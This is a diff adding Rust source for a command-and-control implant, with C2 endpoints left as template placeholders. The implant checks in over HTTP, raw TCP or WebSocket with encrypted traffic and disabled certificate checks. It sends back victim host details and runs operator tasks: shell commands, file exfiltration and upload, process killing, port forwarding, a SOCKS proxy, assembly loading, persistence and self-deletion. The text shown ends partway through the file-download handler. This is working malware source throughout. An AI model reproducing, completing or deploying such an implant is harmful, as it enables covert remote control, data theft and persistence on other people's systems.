@@ -1,0 +1,1361 @@
+use aes_gcm::aead::{Aead, KeyInit};
+use aes_gcm::{Aes256Gcm, Nonce};
+use base64::engine::general_purpose::STANDARD;
+use base64::Engine as _;
+use rand::RngCore;
+use serde::{Deserialize, Serialize};
+use serde_json::{json, Value};
+use std::collections::HashMap;
+use std::env;
+use std::fs;
+use std::io::{Read, Write};
+use std::net::{Shutdown, TcpListener, TcpStream, ToSocketAddrs, UdpSocket};
+use std::path::{Path, PathBuf};
+use std::process::{Command, Stdio};
+use std::str::FromStr;
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::{Arc, Mutex, OnceLock};
+use std::thread;
+use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
+use tungstenite::client::IntoClientRequest;
+use tungstenite::http::HeaderValue;
+use tungstenite::protocol::Message as WsMessage;
+use tungstenite::{client_tls_with_config, Connector};
+
+const SERVER_URL: &str = __SERVER_URL__;
+const CHECK_IN_URL: &str = __CHECK_IN_URL__;
+const TASKS_URL: &str = __TASKS_URL__;
+const RESULT_URL: &str = __RESULT_URL__;
+const FILE_URL: &str = __FILE_URL__;
+const WS_URL: &str = __WS_URL__;
+const TCP_ADDR: &str = __TCP_ADDR__;
+const TRANSPORT: &str = __TRANSPORT__;
+const TRANSPORT_METADATA: &str = __TRANSPORT_METADATA__;
+const IMPLANT_TOKEN: &str = __IMPLANT_TOKEN__;
+const AES_KEY_B64: &str = __AES_KEY_B64__;
+const USER_AGENT: &str = __USER_AGENT__;
+const DEFAULT_SLEEP: u64 = __DEFAULT_SLEEP__;
+const DEFAULT_JITTER: u64 = __DEFAULT_JITTER__;
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+struct CheckInResponse {
+    #[serde(default)]
+    session_id: String,
+    #[serde(default)]
+    next_sleep: u64,
+    #[serde(default)]
+    next_jitter: Option<u64>,
+    #[serde(default)]
+    has_tasks: bool,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+struct TaskEnvelope {
+    #[serde(default)]
+    task_id: String,
+    #[serde(default)]
+    id: String,
+    #[serde(default)]
+    task_type: String,
+    #[serde(default)]
+    payload: Value,
+}
+
+impl TaskEnvelope {
+    fn id(&self) -> &str {
+        if self.task_id.is_empty() {
+            &self.id
+        } else {
+            &self.task_id
+        }
+    }
+}
+
+#[derive(Debug, Default, Serialize)]
+struct TaskReport {
+    task_id: String,
+    success: bool,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    output: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    output_b64: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    error: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    error_b64: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    blob_b64: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    blob_suffix: String,
+    started_at: i64,
+    ended_at: i64,
+}
+
+struct TaskOutcome {
+    output: Vec<u8>,
+    error: Option<String>,
+    blob_b64: String,
+    blob_suffix: String,
+    exit: bool,
+    delete_self: bool,
+}
+
+impl TaskOutcome {
+    fn success(output: impl Into<String>) -> Self {
+        Self {
+            output: output.into().into_bytes(),
+            error: None,
+            blob_b64: String::new(),
+            blob_suffix: String::new(),
+            exit: false,
+            delete_self: false,
+        }
+    }
+
+    fn failure(message: impl Into<String>) -> Self {
+        Self {
+            output: Vec::new(),
+            error: Some(message.into()),
+            blob_b64: String::new(),
+            blob_suffix: String::new(),
+            exit: false,
+            delete_self: false,
+        }
+    }
+}
+
+#[derive(Debug)]
+struct NoCertificateVerification;
+
+impl rustls::client::danger::ServerCertVerifier for NoCertificateVerification {
+    fn verify_server_cert(
+        &self,
+        _end_entity: &rustls::pki_types::CertificateDer<'_>,
+        _intermediates: &[rustls::pki_types::CertificateDer<'_>],
+        _server_name: &rustls::pki_types::ServerName<'_>,
+        _ocsp_response: &[u8],
+        _now: rustls::pki_types::UnixTime,
+    ) -> Result<rustls::client::danger::ServerCertVerified, rustls::Error> {
+        Ok(rustls::client::danger::ServerCertVerified::assertion())
+    }
+
+    fn verify_tls12_signature(
+        &self,
+        message: &[u8],
+        cert: &rustls::pki_types::CertificateDer<'_>,
+        dss: &rustls::DigitallySignedStruct,
+    ) -> Result<rustls::client::danger::HandshakeSignatureValid, rustls::Error> {
+        rustls::crypto::verify_tls12_signature(
+            message,
+            cert,
+            dss,
+            &rustls::crypto::ring::default_provider().signature_verification_algorithms,
+        )
+    }
+
+    fn verify_tls13_signature(
+        &self,
+        message: &[u8],
+        cert: &rustls::pki_types::CertificateDer<'_>,
+        dss: &rustls::DigitallySignedStruct,
+    ) -> Result<rustls::client::danger::HandshakeSignatureValid, rustls::Error> {
+        rustls::crypto::verify_tls13_signature(
+            message,
+            cert,
+            dss,
+            &rustls::crypto::ring::default_provider().signature_verification_algorithms,
+        )
+    }
+
+    fn supported_verify_schemes(&self) -> Vec<rustls::SignatureScheme> {
+        rustls::crypto::ring::default_provider()
+            .signature_verification_algorithms
+            .supported_schemes()
+    }
+}
+
+fn main() {
+    std::panic::set_hook(Box::new(|_| {}));
+    match TRANSPORT {
+        "tcp" => tcp_main(),
+        "ws" => ws_main(),
+        _ => http_main(),
+    }
+}
+
+fn session_token() -> &'static str {
+    static TOKEN: OnceLock<String> = OnceLock::new();
+    TOKEN.get_or_init(|| {
+        let mut bytes = [0u8; 32];
+        rand::thread_rng().fill_bytes(&mut bytes);
+        STANDARD.encode(bytes)
+    })
+}
+
+fn implant_uuid() -> &'static str {
+    static UUID: OnceLock<String> = OnceLock::new();
+    UUID.get_or_init(|| {
+        let mut random = [0u8; 8];
+        rand::thread_rng().fill_bytes(&mut random);
+        format!(
+            "{}-{}-{}",
+            hostname(),
+            std::process::id(),
+            random.iter().map(|value| format!("{value:02x}")).collect::<String>()
+        )
+    })
+}
+
+fn hostname() -> String {
+    env::var("HOSTNAME")
+        .or_else(|_| env::var("COMPUTERNAME"))
+        .ok()
+        .filter(|value| !value.trim().is_empty())
+        .or_else(|| {
+            fs::read_to_string("/proc/sys/kernel/hostname")
+                .ok()
+                .map(|value| value.trim().to_owned())
+                .filter(|value| !value.is_empty())
+        })
+        .or_else(|| {
+            Command::new("hostname")
+                .output()
+                .ok()
+                .and_then(|output| String::from_utf8(output.stdout).ok())
+                .map(|value| value.trim().to_owned())
+                .filter(|value| !value.is_empty())
+        })
+        .unwrap_or_else(|| "unknown".to_owned())
+}
+
+fn username() -> String {
+    env::var("USER")
+        .or_else(|_| env::var("USERNAME"))
+        .unwrap_or_else(|_| "unknown".to_owned())
+}
+
+fn current_exe() -> String {
+    env::current_exe()
+        .ok()
+        .map(|path| path.to_string_lossy().into_owned())
+        .unwrap_or_else(|| "unknown".to_owned())
+}
+
+fn internal_ip() -> String {
+    let socket = match UdpSocket::bind("0.0.0.0:0") {
+        Ok(socket) => socket,
+        Err(_) => return String::new(),
+    };
+    if socket.connect("8.8.8.8:80").is_err() {
+        return String::new();
+    }
+    socket
+        .local_addr()
+        .map(|address| address.ip().to_string())
+        .unwrap_or_default()
+}
+
+fn is_admin() -> bool {
+    #[cfg(unix)]
+    {
+        Command::new("id")
+            .arg("-u")
+            .output()
+            .ok()
+            .and_then(|output| String::from_utf8(output.stdout).ok())
+            .is_some_and(|value| value.trim() == "0")
+    }
+    #[cfg(not(unix))]
+    {
+        false
+    }
+}
+
+fn settings() -> &'static Mutex<(u64, u64)> {
+    static SETTINGS: OnceLock<Mutex<(u64, u64)>> = OnceLock::new();
+    SETTINGS.get_or_init(|| Mutex::new((DEFAULT_SLEEP.max(1), DEFAULT_JITTER.min(100))))
+}
+
+fn sleep_duration() -> Duration {
+    let (base, jitter) = *settings().lock().unwrap_or_else(|error| error.into_inner());
+    if jitter == 0 {
+        return Duration::from_secs(base.max(1));
+    }
+    let span = jitter.saturating_mul(2).saturating_add(1).max(1);
+    let offset = rand::thread_rng().next_u64() % span;
+    let delta = offset as i64 - jitter as i64;
+    let factor = 1.0 + delta as f64 / 100.0;
+    Duration::from_secs_f64((base.max(1) as f64 * factor).max(1.0))
+}
+
+fn current_cwd() -> &'static Mutex<PathBuf> {
+    static CWD: OnceLock<Mutex<PathBuf>> = OnceLock::new();
+    CWD.get_or_init(|| Mutex::new(env::current_dir().unwrap_or_else(|_| PathBuf::from("."))))
+}
+
+fn now_ms() -> i64 {
+    SystemTime::now()
+        .duration_since(UNIX_EPOCH)
+        .map(|duration| duration.as_millis() as i64)
+        .unwrap_or_default()
+}
+
+fn checkin_body() -> Value {
+    let (sleep, jitter) = *settings().lock().unwrap_or_else(|error| error.into_inner());
+    json!({
+        "implant_uuid": implant_uuid(),
+        "uuid": implant_uuid(),
+        "hostname": hostname(),
+        "username": username(),
+        "os": env::consts::OS,
+        "arch": env::consts::ARCH,
+        "pid": std::process::id(),
+        "process_name": Path::new(&current_exe())
+            .file_name()
+            .and_then(|value| value.to_str())
+            .unwrap_or("unknown"),
+        "is_admin": is_admin(),
+        "internal_ip": internal_ip(),
+        "user_agent": USER_AGENT,
+        "sleep_seconds": sleep,
+        "jitter_percent": jitter,
+        "metadata": {
+            "transport": TRANSPORT_METADATA,
+            "cwd": current_cwd().lock().map(|value| value.to_string_lossy().into_owned()).unwrap_or_default(),
+        }
+    })
+}
+
+fn aes_key() -> Result<Vec<u8>, String> {
+    STANDARD
+        .decode(AES_KEY_B64)
+        .map_err(|error| error.to_string())
+}
+
+fn encrypt_gcm(plaintext: &[u8]) -> Result<String, String> {
+    let key = aes_key()?;
+    let cipher = Aes256Gcm::new_from_slice(&key).map_err(|error| error.to_string())?;
+    let mut nonce = [0u8; 12];
+    rand::thread_rng().fill_bytes(&mut nonce);
+    let encrypted = cipher
+        .encrypt(Nonce::from_slice(&nonce), plaintext)
+        .map_err(|error| error.to_string())?;
+    let mut output = nonce.to_vec();
+    output.extend_from_slice(&encrypted);
+    Ok(STANDARD.encode(output))
+}
+
+fn decrypt_gcm(encoded: &str) -> Result<Vec<u8>, String> {
+    let key = aes_key()?;
+    let raw = STANDARD.decode(encoded).map_err(|error| error.to_string())?;
+    if raw.len() < 28 {
+        return Err("ciphertext is too short".into());
+    }
+    let cipher = Aes256Gcm::new_from_slice(&key).map_err(|error| error.to_string())?;
+    cipher
+        .decrypt(Nonce::from_slice(&raw[..12]), &raw[12..])
+        .map_err(|error| error.to_string())
+}
+
+fn decrypt_json(encoded: &str) -> Result<Value, String> {
+    let plain = decrypt_gcm(encoded)?;
+    serde_json::from_slice(&plain).map_err(|error| error.to_string())
+}
+
+fn decode_report_text(bytes: &[u8]) -> (String, String) {
+    if bytes.is_empty() {
+        return (String::new(), String::new());
+    }
+    match std::str::from_utf8(bytes) {
+        Ok(value) => (value.to_owned(), String::new()),
+        Err(_) => (String::new(), STANDARD.encode(bytes)),
+    }
+}
+
+fn build_report(task_id: &str, started: i64, outcome: TaskOutcome) -> TaskReport {
+    let (output, output_b64) = decode_report_text(&outcome.output);
+    let (error, error_b64) = outcome
+        .error
+        .as_deref()
+        .map(|value| decode_report_text(value.as_bytes()))
+        .unwrap_or_default();
+    TaskReport {
+        task_id: task_id.to_owned(),
+        success: outcome.error.is_none(),
+        output,
+        output_b64,
+        error,
+        error_b64,
+        blob_b64: outcome.blob_b64,
+        blob_suffix: outcome.blob_suffix,
+        started_at: started,
+        ended_at: now_ms(),
+    }
+}
+
+fn http_client() -> Result<reqwest::blocking::Client, String> {
+    reqwest::blocking::Client::builder()
+        .danger_accept_invalid_certs(true)
+        .timeout(Duration::from_secs(90))
+        .user_agent(USER_AGENT)
+        .no_proxy()
+        .build()
+        .map_err(|error| error.to_string())
+}
+
+fn http_checkin(client: &reqwest::blocking::Client) -> Result<CheckInResponse, String> {
+    let body = encrypt_gcm(checkin_body().to_string().as_bytes())?;
+    let response = client
+        .post(CHECK_IN_URL)
+        .header("content-type", "application/octet-stream")
+        .header("x-implant-token", IMPLANT_TOKEN)
+        .header("x-session-token", session_token())
+        .body(body)
+        .send()
+        .map_err(|error| error.to_string())?;
+    if !response.status().is_success() {
+        return Err(format!("check-in returned {}", response.status()));
+    }
+    let bytes = response.bytes().map_err(|error| error.to_string())?;
+    decrypt_json(&String::from_utf8_lossy(&bytes))
+        .and_then(|value| serde_json::from_value(value).map_err(|error| error.to_string()))
+}
+
+fn http_tasks(client: &reqwest::blocking::Client, session_id: &str) -> Result<Vec<TaskEnvelope>, String> {
+    let response = client
+        .get(TASKS_URL)
+        .query(&[("session_id", session_id)])
+        .header("x-implant-token", IMPLANT_TOKEN)
+        .header("x-session-token", session_token())
+        .send()
+        .map_err(|error| error.to_string())?;
+    if !response.status().is_success() {
+        return Err(format!("task fetch returned {}", response.status()));
+    }
+    let bytes = response.bytes().map_err(|error| error.to_string())?;
+    let value = decrypt_json(&String::from_utf8_lossy(&bytes))?;
+    value
+        .get("tasks")
+        .cloned()
+        .map(serde_json::from_value)
+        .unwrap_or_else(|| Ok(Vec::new()))
+        .map_err(|error| error.to_string())
+}
+
+fn http_report(client: &reqwest::blocking::Client, report: &TaskReport) {
+    let Ok(body) = encrypt_gcm(&serde_json::to_vec(report).unwrap_or_default()) else {
+        return;
+    };
+    let _ = client
+        .post(RESULT_URL)
+        .header("content-type", "application/octet-stream")
+        .header("x-implant-token", IMPLANT_TOKEN)
+        .header("x-session-token", session_token())
+        .body(body)
+        .send();
+}
+
+fn http_fetch_file(client: &reqwest::blocking::Client, file_id: &str) -> Result<Vec<u8>, String> {
+    let response = client
+        .get(format!("{FILE_URL}{file_id}"))
+        .header("x-implant-token", IMPLANT_TOKEN)
+        .header("x-session-token", session_token())
+        .send()
+        .map_err(|error| error.to_string())?;
+    if !response.status().is_success() {
+        return Err(format!("file fetch returned {}", response.status()));
+    }
+    let bytes = response.bytes().map_err(|error| error.to_string())?;
+    let value = decrypt_json(&String::from_utf8_lossy(&bytes))?;
+    STANDARD
+        .decode(value.get("file_data").and_then(Value::as_str).unwrap_or(""))
+        .map_err(|error| error.to_string())
+}
+
+fn http_main() {
+    let Ok(client) = http_client() else {
+        return;
+    };
+    loop {
+        let checked = http_checkin(&client);
+        if let Ok(checkin) = checked {
+            apply_checkin(&checkin);
+            if checkin.has_tasks && !checkin.session_id.is_empty() {
+                if let Ok(tasks) = http_tasks(&client, &checkin.session_id) {
+                    for task in tasks {
+                        let started = now_ms();
+                        let mut fetch = |file_id: &str| http_fetch_file(&client, file_id);
+                        let outcome = execute_task(&task, &mut fetch);
+                        let should_exit = outcome.exit;
+                        let should_delete = outcome.delete_self;
+                        http_report(&client, &build_report(task.id(), started, outcome));
+                        if should_delete {
+                            schedule_self_delete();
+                        }
+                        if should_exit {
+                            return;
+                        }
+                    }
+                }
+            }
+        }
+        thread::sleep(sleep_duration());
+    }
+}
+
+fn apply_checkin(checkin: &CheckInResponse) {
+    let mut state = settings().lock().unwrap_or_else(|error| error.into_inner());
+    if checkin.next_sleep > 0 {
+        state.0 = checkin.next_sleep;
+    }
+    if let Some(jitter) = checkin.next_jitter {
+        state.1 = jitter.min(100);
+    }
+}
+
+fn tcp_write_frame(stream: &mut TcpStream, encoded: &str) -> Result<(), String> {
+    let bytes = encoded.as_bytes();
+    stream
+        .write_all(&(bytes.len() as u32).to_be_bytes())
+        .and_then(|_| stream.write_all(bytes))
+        .map_err(|error| error.to_string())
+}
+
+fn tcp_read_frame(stream: &mut TcpStream) -> Result<String, String> {
+    let mut header = [0u8; 4];
+    stream.read_exact(&mut header).map_err(|error| error.to_string())?;
+    let length = u32::from_be_bytes(header) as usize;
+    if length == 0 || length > 64 * 1024 * 1024 {
+        return Err("invalid frame size".into());
+    }
+    let mut bytes = vec![0u8; length];
+    stream.read_exact(&mut bytes).map_err(|error| error.to_string())?;
+    String::from_utf8(bytes).map_err(|error| error.to_string())
+}
+
+fn tcp_round_trip(stream: &mut TcpStream, value: &Value) -> Result<Value, String> {
+    let encoded = encrypt_gcm(&serde_json::to_vec(value).unwrap_or_default())?;
+    tcp_write_frame(stream, &encoded)?;
+    let response = tcp_read_frame(stream)?;
+    decrypt_json(&response)
+}
+
+fn tcp_checkin(stream: &mut TcpStream) -> Result<CheckInResponse, String> {
+    let value = tcp_round_trip(
+        stream,
+        &json!({"op": "check_in", "token": IMPLANT_TOKEN, "check": checkin_body()}),
+    )?;
+    serde_json::from_value(value).map_err(|error| error.to_string())
+}
+
+fn tcp_tasks(stream: &mut TcpStream, session_id: &str) -> Result<Vec<TaskEnvelope>, String> {
+    let value = tcp_round_trip(
+        stream,
+        &json!({"op": "tasks", "token": IMPLANT_TOKEN, "session_id": session_id}),
+    )?;
+    value
+        .get("tasks")
+        .cloned()
+        .map(serde_json::from_value)
+        .unwrap_or_else(|| Ok(Vec::new()))
+        .map_err(|error| error.to_string())
+}
+
+fn tcp_report(stream: &mut TcpStream, report: &TaskReport) {
+    let _ = tcp_round_trip(
+        stream,
+        &json!({"op": "result", "token": IMPLANT_TOKEN, "result": report}),
+    );
+}
+
+fn tcp_fetch_file(stream: &mut TcpStream, file_id: &str) -> Result<Vec<u8>, String> {
+    let value = tcp_round_trip(
+        stream,
+        &json!({"op": "file", "token": IMPLANT_TOKEN, "file": {"file_id": file_id}}),
+    )?;
+    STANDARD
+        .decode(value.get("file_data").and_then(Value::as_str).unwrap_or(""))
+        .map_err(|error| error.to_string())
+}
+
+fn tcp_main() {
+    loop {
+        let Ok(mut stream) = TcpStream::connect(TCP_ADDR) else {
+            thread::sleep(sleep_duration());
+            continue;
+        };
+        let _ = stream.set_read_timeout(Some(Duration::from_secs(120)));
+        let _ = stream.set_write_timeout(Some(Duration::from_secs(30)));
+        if stream.write_all(b"CSB1").is_err() {
+            thread::sleep(sleep_duration());
+            continue;
+        }
+        'session: loop {
+            let Ok(checkin) = tcp_checkin(&mut stream) else {
+                break;
+            };
+            apply_checkin(&checkin);
+            if checkin.has_tasks && !checkin.session_id.is_empty() {
+                let Ok(tasks) = tcp_tasks(&mut stream, &checkin.session_id) else {
+                    break;
+                };
+                for task in tasks {
+                    let started = now_ms();
+                    let mut fetch = |file_id: &str| tcp_fetch_file(&mut stream, file_id);
+                    let outcome = execute_task(&task, &mut fetch);
+                    let should_exit = outcome.exit;
+                    let should_delete = outcome.delete_self;
+                    tcp_report(&mut stream, &build_report(task.id(), started, outcome));
+                    if should_delete {
+                        schedule_self_delete();
+                    }
+                    if should_exit {
+                        return;
+                    }
+                }
+            }
+            if checkin.next_sleep == 0 {
+                break 'session;
+            }
+            thread::sleep(sleep_duration());
+        }
+        let _ = stream.shutdown(Shutdown::Both);
+        thread::sleep(sleep_duration());
+    }
+}
+
+fn ws_connect() -> Result<
+    (
+        tungstenite::WebSocket<tungstenite::stream::MaybeTlsStream<TcpStream>>,
+        tungstenite::handshake::client::Response,
+    ),
+    String,
+> {
+    let _ = rustls::crypto::ring::default_provider().install_default();
+    let parsed = url::Url::parse(WS_URL).map_err(|error| error.to_string())?;
+    let host = parsed.host_str().ok_or_else(|| "websocket URL has no host".to_owned())?;
+    let port = parsed.port_or_known_default().ok_or_else(|| "websocket URL has no port".to_owned())?;
+    let host_for_socket = host.trim_start_matches('[').trim_end_matches(']');
+    let address = format!("{host_for_socket}:{port}");
+    let socket = address
+        .to_socket_addrs()
+        .map_err(|error| error.to_string())?
+        .next()
+        .ok_or_else(|| "websocket address did not resolve".to_owned())?;
+    let stream = TcpStream::connect(address)
+        .or_else(|_| TcpStream::connect(socket))
+        .map_err(|error| error.to_string())?;
+    let _ = stream.set_read_timeout(Some(Duration::from_secs(15)));
+    let _ = stream.set_write_timeout(Some(Duration::from_secs(30)));
+    let mut request = WS_URL.into_client_request().map_err(|error| error.to_string())?;
+    request.headers_mut().insert(
+        "x-implant-token",
+        HeaderValue::from_str(IMPLANT_TOKEN).map_err(|error| error.to_string())?,
+    );
+    request.headers_mut().insert(
+        "x-session-token",
+        HeaderValue::from_str(session_token()).map_err(|error| error.to_string())?,
+    );
+    let connector = if parsed.scheme() == "wss" {
+        let tls = rustls::ClientConfig::builder()
+            .dangerous()
+            .with_custom_certificate_verifier(Arc::new(NoCertificateVerification))
+            .with_no_client_auth();
+        Some(Connector::Rustls(Arc::new(tls)))
+    } else {
+        None
+    };
+    client_tls_with_config(request, stream, None, connector).map_err(|error| error.to_string())
+}
+
+fn ws_send(
+    socket: &mut tungstenite::WebSocket<tungstenite::stream::MaybeTlsStream<TcpStream>>,
+    frame_type: &str,
+    data: Value,
+) -> Result<(), String> {
+    let encoded = encrypt_gcm(
+        serde_json::to_vec(&json!({"type": frame_type, "data": data}))
+            .map_err(|error| error.to_string())?
+            .as_slice(),
+    )?;
+    socket
+        .send(WsMessage::Text(encoded.into()))
+        .map_err(|error| error.to_string())
+}
+
+fn ws_main() {
+    loop {
+        let Ok((mut socket, _)) = ws_connect() else {
+            thread::sleep(sleep_duration());
+            continue;
+        };
+        if ws_send(&mut socket, "checkin", checkin_body()).is_err() {
+            thread::sleep(sleep_duration());
+            continue;
+        }
+        loop {
+            match socket.read() {
+                Ok(WsMessage::Text(text)) => {
+                    let Ok(envelope) = decrypt_json(&text) else {
+                        continue;
+                    };
+                    if envelope.get("type").and_then(Value::as_str) != Some("task") {
+                        continue;
+                    }
+                    let Ok(task) = serde_json::from_value::<TaskEnvelope>(
+                        envelope.get("data").cloned().unwrap_or(Value::Null),
+                    ) else {
+                        continue;
+                    };
+                    let started = now_ms();
+                    let mut fetch = |_file_id: &str| -> Result<Vec<u8>, String> {
+                        Err("upload task is unavailable over websocket transport".into())
+                    };
+                    let outcome = execute_task(&task, &mut fetch);
+                    let should_exit = outcome.exit;
+                    let should_delete = outcome.delete_self;
+                    let _ = ws_send(
+                        &mut socket,
+                        "result",
+                        serde_json::to_value(build_report(task.id(), started, outcome)).unwrap_or_default(),
+                    );
+                    if should_delete {
+                        schedule_self_delete();
+                    }
+                    if should_exit {
+                        return;
+                    }
+                }
+                Ok(WsMessage::Ping(payload)) => {
+                    let _ = socket.send(WsMessage::Pong(payload));
+                }
+                Ok(WsMessage::Close(_)) => break,
+                Err(tungstenite::Error::Io(error))
+                    if matches!(
+                        error.kind(),
+                        std::io::ErrorKind::WouldBlock | std::io::ErrorKind::TimedOut
+                    ) =>
+                {
+                    if ws_send(&mut socket, "checkin", checkin_body()).is_err() {
+                        break;
+                    }
+                }
+                Err(_) => break,
+                _ => {}
+            }
+        }
+        thread::sleep(sleep_duration());
+    }
+}
+
+fn execute_task(
+    task: &TaskEnvelope,
+    fetch_file: &mut dyn FnMut(&str) -> Result<Vec<u8>, String>,
+) -> TaskOutcome {
+    let task_type = if task.task_type.is_empty() {
+        "shell"
+    } else {
+        task.task_type.as_str()
+    };
+    let payload = task.payload.as_object();
+    let value = |key: &str| payload.and_then(|map| map.get(key)).and_then(Value::as_str).unwrap_or("");
+    let number = |key: &str| payload.and_then(|map| map.get(key)).and_then(Value::as_u64);
+    match task_type.to_ascii_lowercase().as_str() {
+        "exec" | "shell" => run_command(
+            value("command"),
+            value("cwd"),
+            number("timeout_seconds").or_else(|| number("timeout")).unwrap_or(60),
+        ),
+        "pwd" => TaskOutcome::success(
+            current_cwd()
+                .lock()
+                .map(|path| path.to_string_lossy().into_owned())
+                .unwrap_or_default(),
+        ),
+        "cd" => task_cd(value("path")),
+        "ls" => task_ls(value("path")),
+        "ps" => {
+            let command = if cfg!(windows) { "tasklist" } else { "ps aux" };
+            run_command(command, "", 30)
+        }
+        "kill_proc" => task_kill_proc(number("pid")),
+        "download" => task_download(if value("remote_path").is_empty() { value("path") } else { value("remote_path") }),
+        "upload" => task_upload(value("remote_path"), value("file_id"), fetch_file),
+        "screenshot" => task_screenshot(),
+        "sleep" => task_sleep(payload.and_then(|map| map.get("seconds").or_else(|| map.get("sleep_seconds"))),
+            payload.and_then(|map| map.get("jitter").or_else(|| map.get("jitter_percent")))),
+        "exit" => {
+            let mut outcome = TaskOutcome::success("exiting");
+            outcome.exit = true;
+            outcome
+        }
+        "self_delete" => {
+            let mut outcome = TaskOutcome::success("self delete scheduled");
+            outcome.exit = true;
+            outcome.delete_self = true;
+            outcome
+        }
+        "port_fwd" => task_port_forward(
+            value("action"),
+            number("local_port").unwrap_or(0) as u16,
+            value("remote_host"),
+            number("remote_port").unwrap_or(0) as u16,
+        ),
+        "socks_start" => task_socks_start(number("port").unwrap_or(1080) as u16),
+        "socks_stop" => stop_socks(),
+        "load_assembly" => task_load_assembly(value("data"), value("file_id"), value("args"), fetch_file),
+        "persist" => task_persist(value("method")),
+        other => TaskOutcome::failure(format!("unsupported task type: {other}")),
+    }
+}
+
+fn run_shell_argv(command: &str, cwd: &Path, timeout_seconds: u64) -> (Vec<u8>, Option<String>) {
+    #[cfg(windows)]
+    let mut child = Command::new("cmd")
+        .args(["/C", command])
+        .current_dir(cwd)
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn();
+    #[cfg(not(windows))]
+    let mut child = Command::new("/bin/sh")
+        .args(["-c", command])
+        .current_dir(cwd)
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn();
+    let mut child = match child {
+        Ok(child) => child,
+        Err(error) => return (Vec::new(), Some(error.to_string())),
+    };
+    let mut stdout = child.stdout.take();
+    let mut stderr = child.stderr.take();
+    let stdout_reader = thread::spawn(move || {
+        let mut output = Vec::new();
+        if let Some(pipe) = stdout.as_mut() {
+            let _ = pipe.read_to_end(&mut output);
+        }
+        output
+    });
+    let stderr_reader = thread::spawn(move || {
+        let mut output = Vec::new();
+        if let Some(pipe) = stderr.as_mut() {
+            let _ = pipe.read_to_end(&mut output);
+        }
+        output
+    });
+    let deadline = Instant::now() + Duration::from_secs(timeout_seconds.max(1));
+    let status = loop {
+        match child.try_wait() {
+            Ok(Some(status)) => break Ok(status),
+            Ok(None) if Instant::now() < deadline => thread::sleep(Duration::from_millis(25)),
+            Ok(None) => {
+                let _ = child.kill();
+                let _ = child.wait();
+                break Err("command timed out".to_owned());
+            }
+            Err(error) => break Err(error.to_string()),
+        }
+    };
+    let mut output = stdout_reader.join().unwrap_or_default();
+    output.extend(stderr_reader.join().unwrap_or_default());
+    let error = match status {
+        Err(error) => Some(error),
+        Ok(status) if !status.success() => Some(format!("command exited with {status}")),
+        Ok(_) => None,
+    };
+    (output, error)
+}
+
+fn run_command(command: &str, cwd: &str, timeout_seconds: u64) -> TaskOutcome {
+    if command.trim().is_empty() {
+        return TaskOutcome::failure("command is empty");
+    }
+    let path = if cwd.trim().is_empty() {
+        current_cwd().lock().map(|value| value.clone()).unwrap_or_else(|_| PathBuf::from("."))
+    } else {
+        let candidate = PathBuf::from(cwd);
+        if candidate.is_absolute() {
+            candidate
+        } else {
+            current_cwd()
+                .lock()
+                .map(|value| value.join(&candidate))
+                .unwrap_or(candidate)
+        }
+    };
+    let (output, error) = run_shell_argv(command, &path, timeout_seconds);
+    TaskOutcome {
+        output,
+        error,
+        blob_b64: String::new(),
+        blob_suffix: String::new(),
+        exit: false,
+        delete_self: false,
+    }
+}
+
+fn task_cd(path: &str) -> TaskOutcome {
+    if path.trim().is_empty() {
+        return TaskOutcome::failure("path is empty");
+    }
+    let candidate = PathBuf::from(path);
+    let candidate = if candidate.is_absolute() {
+        candidate
+    } else {
+        current_cwd()
+            .lock()
+            .map(|value| value.join(&candidate))
+            .unwrap_or(candidate)
+    };
+    match fs::canonicalize(&candidate) {
+        Ok(resolved) if resolved.is_dir() => {
+            let mut cwd = current_cwd().lock().unwrap_or_else(|error| error.into_inner());
+            *cwd = resolved.clone();
+            TaskOutcome::success(resolved.to_string_lossy().into_owned())
+        }
+        Ok(_) => TaskOutcome::failure("not a directory"),
+        Err(error) => TaskOutcome::failure(error.to_string()),
+    }
+}
+
+fn task_ls(path: &str) -> TaskOutcome {
+    let requested = if path.trim().is_empty() { "." } else { path };
+    let candidate = PathBuf::from(requested);
+    let candidate = if candidate.is_absolute() {
+        candidate
+    } else {
+        current_cwd()
+            .lock()
+            .map(|value| value.join(&candidate))
+            .unwrap_or(candidate)
+    };
+    let entries = match fs::read_dir(candidate) {
+        Ok(entries) => entries,
+        Err(error) => return TaskOutcome::failure(error.to_string()),
+    };
+    let mut lines = Vec::new();
+    for entry in entries.flatten() {
+        let metadata = entry.metadata().ok();
+        let kind = if entry.file_type().map(|value| value.is_dir()).unwrap_or(false) {
+            "dir"
+        } else {
+            "file"
+        };
+        let size = metadata.as_ref().map(|value| value.len()).unwrap_or(0);
+        lines.push(format!("{kind}\t{size}\t{}", entry.file_name().to_string_lossy()));
+    }
+    lines.sort();
+    TaskOutcome::success(lines.join("\n"))
+}
+
+fn task_kill_proc(pid: Option<u64>) -> TaskOutcome {
+    let Some(pid) = pid.filter(|value| *value > 0) else {
+        return TaskOutcome::failure("invalid pid");
+    };
+    #[cfg(windows)]
+    let outcome = Command::new("taskkill")
+        .args(["/PID", &pid.to_string(), "/F"])
+        .output();
+    #[cfg(not(windows))]
+    let outcome = Command::new("kill").args(["-9", &pid.to_string()]).output();
+    match outcome {
+        Ok(output) if output.status.success() => TaskOutcome::success("killed"),
+        Ok(output) => TaskOutcome::failure(String::from_utf8_lossy(&output.stderr).into_owned()),
+        Err(error) => TaskOutcome::failure(error.to_string()),
+    }
+}
+
+fn task_download(path: &str) -> TaskOutcome {
+    if path.trim().is_empty() {
+        return TaskOutcome::failure("path is empty");
+    }
+    let candidate = PathBuf::from(path);
+    let candidate = if candidate.is_absolute() {
+        candidate
+    } else {
+        current_cwd()
+            .lock()
+            .map(|value| value.join(&candidate))
+            .unwrap_or(candidate)
+    };
+    match fs::read(&candidate) {
+        Ok(data) => {
+            let suffix = candidate
+                .extension()
+                .and_then(|value| value.to_str())
+                .map(|value| format!(".{value}"))
+                .unwrap_or_else(|| ".bin".into());
